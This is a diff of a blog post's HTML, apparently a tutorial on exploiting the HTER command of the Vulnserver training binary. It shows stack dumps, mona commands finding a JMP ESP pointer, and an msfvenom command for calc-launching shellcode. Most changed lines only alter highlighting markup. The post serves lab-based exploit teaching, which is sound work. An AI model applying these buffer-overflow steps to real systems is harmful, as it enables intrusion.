@@ -99,17 +99,17 @@
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="hter crash" src="/assets/img/vulnserver_hter_10_poc.png"/></div></div></p>
 <h2 id="stack-confusion">Stack Confusion<a class="headerlink" href="#stack-confusion" title="Permanent link"> </a></h2>
 <p>The PoC successfully crashes the server. But you can observe odd behavior:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>00DEF5B8   00DEF5C8
-00DEF5BC   00744A08
-00DEF5C0   <span class="m">00740000</span>
-00DEF5C4   <span class="m">00000103</span>
-00DEF5C8   AAAAAAAA
-00DEF5CC   AAAAAAAA
-00DEF5D0   AAAAAAAA
-00DEF5D4   AAAAAAAA
-00DEF5D8   AAAAAAAA
-00DEF5DC   AAAAAAAA
-00DEF5E0   AAAAAAAA
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>00DEF5B8<span class="w">   </span>00DEF5C8
+00DEF5BC<span class="w">   </span>00744A08
+00DEF5C0<span class="w">   </span><span class="m">00740000</span>
+00DEF5C4<span class="w">   </span><span class="m">00000103</span>
+00DEF5C8<span class="w">   </span>AAAAAAAA
+00DEF5CC<span class="w">   </span>AAAAAAAA
+00DEF5D0<span class="w">   </span>AAAAAAAA
+00DEF5D4<span class="w">   </span>AAAAAAAA
+00DEF5D8<span class="w">   </span>AAAAAAAA
+00DEF5DC<span class="w">   </span>AAAAAAAA
+00DEF5E0<span class="w">   </span>AAAAAAAA
 </code></pre></div></div></div>
 <p>Our <code>b'A'</code> input bytes get turned into the hex values <code>0xA</code> directly instead of their <code>0x41</code> byte values that you would normally expect. </p>
 <p>And the server does not crash when you send some characters outside of the hex range [0-9a-f] (e.g. a payload like <code>b"gghhiijj" * 1024</code>).</p>
@@ -121,12 +121,12 @@
 <span class="n">buf</span> <span class="o">+=</span> <span class="sa">b</span><span class="s2">"</span><span class="se">\n</span><span class="s2">"</span>
 </code></pre></div></div></div>
 <p>The result is still not as expected:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0102F5C8   <span class="m">14141414</span>
-0102F5CC   <span class="m">14141414</span>
-0102F5D0   <span class="m">14141414</span>
-0102F5D4   <span class="m">14141414</span>
-0102F5D8   <span class="m">14141414</span>
-0102F5DC   <span class="m">14141414</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0102F5C8<span class="w">   </span><span class="m">14141414</span>
+0102F5CC<span class="w">   </span><span class="m">14141414</span>
+0102F5D0<span class="w">   </span><span class="m">14141414</span>
+0102F5D4<span class="w">   </span><span class="m">14141414</span>
+0102F5D8<span class="w">   </span><span class="m">14141414</span>
+0102F5DC<span class="w">   </span><span class="m">14141414</span>
 </code></pre></div></div></div>
 <p>Our b"41" input appears to get changed to b"14".</p>
 <p>I fought with this challenge for a while and thought maybe the nibbles of the bytes get reversed (Note: 1 Byte = 2 Nibbles).</p>
@@ -134,12 +134,12 @@
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="n">buf</span> <span class="o">+=</span> <span class="sa">b</span><span class="s2">"11223344"</span> <span class="o">*</span> <span class="n">size</span>
 </code></pre></div></div></div>
 <p>I got a vastly different result:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>010FF5C8   <span class="m">41342312</span>
-010FF5CC   <span class="m">41342312</span>
-010FF5D0   <span class="m">41342312</span>
-010FF5D4   <span class="m">41342312</span>
-010FF5D8   <span class="m">41342312</span>
-010FF5DC   <span class="m">41342312</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>010FF5C8<span class="w">   </span><span class="m">41342312</span>
+010FF5CC<span class="w">   </span><span class="m">41342312</span>
+010FF5D0<span class="w">   </span><span class="m">41342312</span>
+010FF5D4<span class="w">   </span><span class="m">41342312</span>
+010FF5D8<span class="w">   </span><span class="m">41342312</span>
+010FF5DC<span class="w">   </span><span class="m">41342312</span>
 </code></pre></div></div></div>
 <p>And this was even more confusing.</p>
 <p>As it turns out this is just an alignment issue.</p>
@@ -153,15 +153,15 @@
 <span class="n">buf</span> <span class="o">+=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"11223344"</span> <span class="o">+</span> <span class="sa">b</span><span class="s2">"aabbccdd"</span><span class="p">)</span> <span class="o">*</span> <span class="n">size</span> <span class="c1"># test string</span>
 </code></pre></div></div></div>
 <p>Now the result looks as you would expect:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>00FDF5C4   <span class="m">00000103</span>
-00FDF5C8   <span class="m">44332211</span>
-00FDF5CC   DDCCBBAA
-00FDF5D0   <span class="m">44332211</span>
-00FDF5D4   DDCCBBAA
-00FDF5D8   <span class="m">44332211</span>
-00FDF5DC   DDCCBBAA
-00FDF5E0   <span class="m">44332211</span>
-00FDF5E4   DDCCBBAA
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>00FDF5C4<span class="w">   </span><span class="m">00000103</span>
+00FDF5C8<span class="w">   </span><span class="m">44332211</span>
+00FDF5CC<span class="w">   </span>DDCCBBAA
+00FDF5D0<span class="w">   </span><span class="m">44332211</span>
+00FDF5D4<span class="w">   </span>DDCCBBAA
+00FDF5D8<span class="w">   </span><span class="m">44332211</span>
+00FDF5DC<span class="w">   </span>DDCCBBAA
+00FDF5E0<span class="w">   </span><span class="m">44332211</span>
+00FDF5E4<span class="w">   </span>DDCCBBAA
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="hter alignment" src="/assets/img/vulnserver_hter_20_alignment.png"/></div></div></p>
 <h2 id="eip-offset">EIP Offset<a class="headerlink" href="#eip-offset" title="Permanent link"> </a></h2>
@@ -195,16 +195,16 @@
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="EIP and ESP under control" src="/assets/img/vulnserver_hter_30_eip_control.png"/></div></div></p>
 <h2 id="conversion">Conversion<a class="headerlink" href="#conversion" title="Permanent link"> </a></h2>
 <p>Converting individual bytes into a hex string is rather easy in python3:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ python3
-&gt;&gt;&gt; 
-&gt;&gt;&gt; <span class="nb">test</span> <span class="o">=</span> b<span class="s2">"A"</span>
-&gt;&gt;&gt; <span class="nb">test</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>python3
+&gt;&gt;&gt;<span class="w"> </span>
+&gt;&gt;&gt;<span class="w"> </span><span class="nb">test</span><span class="w"> </span><span class="o">=</span><span class="w"> </span>b<span class="s2">"A"</span>
+&gt;&gt;&gt;<span class="w"> </span><span class="nb">test</span>
 b<span class="s1">'A'</span>
-&gt;&gt;&gt; test.hex<span class="o">()</span>
+&gt;&gt;&gt;<span class="w"> </span>test.hex<span class="o">()</span>
 <span class="s1">'41'</span>
 </code></pre></div></div></div>
 <p>It is also easy to turn that ascii hex string into bytes:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;&gt;&gt; test.hex<span class="o">()</span>.encode<span class="o">(</span><span class="s2">"utf-8"</span><span class="o">)</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>&gt;&gt;&gt;<span class="w"> </span>test.hex<span class="o">()</span>.encode<span class="o">(</span><span class="s2">"utf-8"</span><span class="o">)</span>
 b<span class="s1">'41'</span>
 </code></pre></div></div></div>
 <p>Put together this converter function allows us to convert our shellcode:</p>
@@ -253,38 +253,38 @@ b<span class="s1">'41'</span>
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Compare badchar test string" src="/assets/img/vulnserver_hter_40_badchars.png"/></div></div></p>
 <p>Mona does not find any other badchars:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona compare -f Y:<span class="se">\b</span>adchars.bin -a 00EBF9CC
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>compare<span class="w"> </span>-f<span class="w"> </span>Y:<span class="se">\b</span>adchars.bin<span class="w"> </span>-a<span class="w"> </span>00EBF9CC
 unmodified
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Compare badchar test string" src="/assets/img/vulnserver_hter_44_badchars.png"/></div></div></p>
 <h2 id="jmp-esp">JMP ESP<a class="headerlink" href="#jmp-esp" title="Permanent link"> </a></h2>
 <p>We can re-use the JMP ESP address we found for TRUN. But for completness sake, here are the mona commands again.</p>
 <p>Find modules without protections:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona modules
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>modules
 
-modules with disables protections:
+modules<span class="w"> </span>with<span class="w"> </span>disables<span class="w"> </span>protections:
 
-<span class="nv">Message</span><span class="o">=</span> 0x00400000 <span class="p">|</span> 0x00407000 <span class="p">|</span> 0x00007000 <span class="p">|</span> False  <span class="p">|</span> False   <span class="p">|</span> False <span class="p">|</span>  False   <span class="p">|</span> False  <span class="p">|</span> -1.0- <span class="o">[</span>vulnserver.exe<span class="o">]</span> <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\v</span>ulnserver.exe<span class="o">)</span>
-<span class="nv">Message</span><span class="o">=</span> 0x62500000 <span class="p">|</span> 0x62508000 <span class="p">|</span> 0x00008000 <span class="p">|</span> False  <span class="p">|</span> False   <span class="p">|</span> False <span class="p">|</span>  False   <span class="p">|</span> False  <span class="p">|</span> -1.0- <span class="o">[</span>essfunc.dll<span class="o">]</span> <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="nv">Message</span><span class="o">=</span><span class="w"> </span>0x00400000<span class="w"> </span><span class="p">|</span><span class="w"> </span>0x00407000<span class="w"> </span><span class="p">|</span><span class="w"> </span>0x00007000<span class="w"> </span><span class="p">|</span><span class="w"> </span>False<span class="w">  </span><span class="p">|</span><span class="w"> </span>False<span class="w">   </span><span class="p">|</span><span class="w"> </span>False<span class="w"> </span><span class="p">|</span><span class="w">  </span>False<span class="w">   </span><span class="p">|</span><span class="w"> </span>False<span class="w">  </span><span class="p">|</span><span class="w"> </span>-1.0-<span class="w"> </span><span class="o">[</span>vulnserver.exe<span class="o">]</span><span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\v</span>ulnserver.exe<span class="o">)</span>
+<span class="nv">Message</span><span class="o">=</span><span class="w"> </span>0x62500000<span class="w"> </span><span class="p">|</span><span class="w"> </span>0x62508000<span class="w"> </span><span class="p">|</span><span class="w"> </span>0x00008000<span class="w"> </span><span class="p">|</span><span class="w"> </span>False<span class="w">  </span><span class="p">|</span><span class="w"> </span>False<span class="w">   </span><span class="p">|</span><span class="w"> </span>False<span class="w"> </span><span class="p">|</span><span class="w">  </span>False<span class="w">   </span><span class="p">|</span><span class="w"> </span>False<span class="w">  </span><span class="p">|</span><span class="w"> </span>-1.0-<span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
 </code></pre></div></div></div>
 <p>The metasploit tool <code>msf-nasm_shell</code> gives us the right byte sequence to search for:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msf-nasm_shell
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msf-nasm_shell
 
-nasm &gt; jmp esp
-<span class="m">00000000</span> FFE4 jmp esp
+nasm<span class="w"> </span>&gt;<span class="w"> </span>jmp<span class="w"> </span>esp
+<span class="m">00000000</span><span class="w"> </span>FFE4<span class="w"> </span>jmp<span class="w"> </span>esp
 </code></pre></div></div></div>
 <p>Find the byte sequence for JMP ESP <code>FFE4</code> in the previously identified modules.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona find -s <span class="s2">"\xff\xe4"</span> -m essfunc.dll
-    0x625011af : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011bb : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011c7 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011d3 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011df : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011eb : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x625011f7 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x62501203 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span> ascii <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-    0x62501205 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span> ascii <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-      Found a total of <span class="m">9</span> pointers
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>find<span class="w"> </span>-s<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span>-m<span class="w"> </span>essfunc.dll
+<span class="w">    </span>0x625011af<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011bb<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011c7<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011d3<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011df<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011eb<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x625011f7<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x62501203<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>ascii<span class="w"> </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">    </span>0x62501205<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>ascii<span class="w"> </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="w">      </span>Found<span class="w"> </span>a<span class="w"> </span>total<span class="w"> </span>of<span class="w"> </span><span class="m">9</span><span class="w"> </span>pointers
 </code></pre></div></div></div>
 <p>The first address does not contain any of our badchars and is executable so it should be usable.</p>
 <p>We have to turn the address into a hex string in little endian byte order and then we can insert it where our <code>BBBB</code> were.</p>
@@ -345,7 +345,7 @@ nasm &gt; jmp esp
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="JMP ESP" src="/assets/img/vulnserver_hter_50_jmp_esp.png"/></div></div></p>
 <h2 id="pop-calc">Pop Calc<a class="headerlink" href="#pop-calc" title="Permanent link"> </a></h2>
 <p>Msfvenom once again creates the necessary shellcode for us:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msfvenom -p windows/exec <span class="nv">CMD</span><span class="o">=</span>calc.exe -b <span class="s1">'\x00\x0A'</span> -f python -v payload
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/exec<span class="w"> </span><span class="nv">CMD</span><span class="o">=</span>calc.exe<span class="w"> </span>-b<span class="w"> </span><span class="s1">'\x00\x0A'</span><span class="w"> </span>-f<span class="w"> </span>python<span class="w"> </span>-v<span class="w"> </span>payload
 </code></pre></div></div></div>
 <p>Once you run it through our converter function the shellcode becomes usable:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -524,12 +524,12 @@ nasm &gt; jmp esp
                             </span>
                         </section>
                         <section class="article-meta-section">
-                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-30 16:01:00">September 30, 2021</time></span>
+                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-30 12:01:00-04:00">September 30, 2021</time></span>
                     
                         </section> 
                         <section class="article-meta-section">
                             
-                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-30 16:01:00">September 30, 2021</time></span>
+                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-30 12:01:00-04:00">September 30, 2021</time></span>
                         </section>
                     </div>
                 </article>
@@ -542,7 +542,7 @@ nasm &gt; jmp esp
     <!--<li><a href="/feed.xml"><i class="fas fa-fw fa-rss-square" aria-hidden="true"></i> Feed</a></li>-->
     <li><a href="https://twitter.com/cybercereals" rel="nofollow noopener noreferrer"><i class="fab fa-fw fa-twitter" aria-hidden="true"></i> Twitter</a></li>
 </ul>
-<div class="copyright-notice">© 2021 secoats</div>
+<div class="copyright-notice">© 2021-2026 secoats</div>
                     </div>
                 </footer>
             </div>
